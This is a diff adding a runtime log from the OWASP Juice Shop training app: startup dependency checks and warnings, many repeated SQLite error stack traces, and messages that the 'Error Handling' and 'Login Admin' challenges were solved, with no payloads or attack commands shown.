@@ -1,0 +1,701 @@
+info: Detected Node.js version v24.22.3 (SUCCESS)
+info: Detected OS linux (SUCCESS)
+info: Detected CPU x64 (SUCCESS)
+info: Configuration default validated (SUCCESS)
+info: Entity models 22 of 22 are initialized (SUCCESS)
+info: Required file server.js is present (SUCCESS)
+info: Required file index.html is present (SUCCESS)
+info: Required file styles.css is present (SUCCESS)
+info: Required file main.js is present (SUCCESS)
+info: Required file polyfills.js is present (SUCCESS)
+info: Required file matching /^hacking-instructor-.+\.js$/ is present (SUCCESS)
+info: Port 3000 is available (SUCCESS)
+info: All dependencies in ./package.json are satisfied (SUCCESS)
+info: Domain https://www.alchemy.com/ is reachable (SUCCESS)
+warn: Environment variable ALCHEMY_API_KEY is not present (WARNING)
+warn: "Mint the Honey Pot" challenge will not work as intended without a valid ALCHEMY_API_KEY
+warn: "Wallet Depletion" challenge will not work as intended without a valid ALCHEMY_API_KEY
+info: Check https://howto-web3.owasp-juice.shop for instructions on how to set up and configure the Alchemy API
+warn: Domain http://localhost:11434/v1 is not reachable (WARNING)
+warn: "Chatbot Prompt Injection" challenge will not work as intended without access to http://localhost:11434/v1
+warn: "Greedy Chatbot Manipulation" challenge will not work as intended without access to http://localhost:11434/v1
+warn: "AI Debugging" challenge will not work as intended without access to http://localhost:11434/v1
+warn: "System Prompt Extraction" challenge will not work as intended without access to http://localhost:11434/v1
+info: Check https://howto-llm.owasp-juice.shop for instructions on how to set up and configure the LLM API
+info: Server listening on port 3000
+info: Detected Node.js version v24.22.3 (SUCCESS)
+info: Detected OS linux (SUCCESS)
+info: Detected CPU x64 (SUCCESS)
+info: Configuration default validated (SUCCESS)
+info: Entity models 22 of 22 are initialized (SUCCESS)
+info: Port 3000 is available (SUCCESS)
+info: Required file server.js is present (SUCCESS)
+info: Required file index.html is present (SUCCESS)
+info: Required file main.js is present (SUCCESS)
+info: Required file polyfills.js is present (SUCCESS)
+info: Required file styles.css is present (SUCCESS)
+info: Required file matching /^hacking-instructor-.+\.js$/ is present (SUCCESS)
+info: All dependencies in ./package.json are satisfied (SUCCESS)
+info: Domain https://www.alchemy.com/ is reachable (SUCCESS)
+warn: Environment variable ALCHEMY_API_KEY is not present (WARNING)
+warn: "Mint the Honey Pot" challenge will not work as intended without a valid ALCHEMY_API_KEY
+warn: "Wallet Depletion" challenge will not work as intended without a valid ALCHEMY_API_KEY
+info: Check https://howto-web3.owasp-juice.shop for instructions on how to set up and configure the Alchemy API
+warn: Domain http://localhost:11434/v1 is not reachable (WARNING)
+warn: "Chatbot Prompt Injection" challenge will not work as intended without access to http://localhost:11434/v1
+warn: "Greedy Chatbot Manipulation" challenge will not work as intended without access to http://localhost:11434/v1
+warn: "AI Debugging" challenge will not work as intended without access to http://localhost:11434/v1
+warn: "System Prompt Extraction" challenge will not work as intended without access to http://localhost:11434/v1
+info: Check https://howto-llm.owasp-juice.shop for instructions on how to set up and configure the LLM API
+info: Server listening on port 3000
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+info: Solved 1-star errorHandlingChallenge (Error Handling)
+info: Cheat score for trivial errorHandlingChallenge solved in 2min (expected ~0min) with hints allowed: 0
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+info: Solved 2-star loginAdminChallenge (Login Admin)
+info: Cheat score for tutorial loginAdminChallenge solved in 0min (expected ~2min) with hints allowed: 0.9151083333333333
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
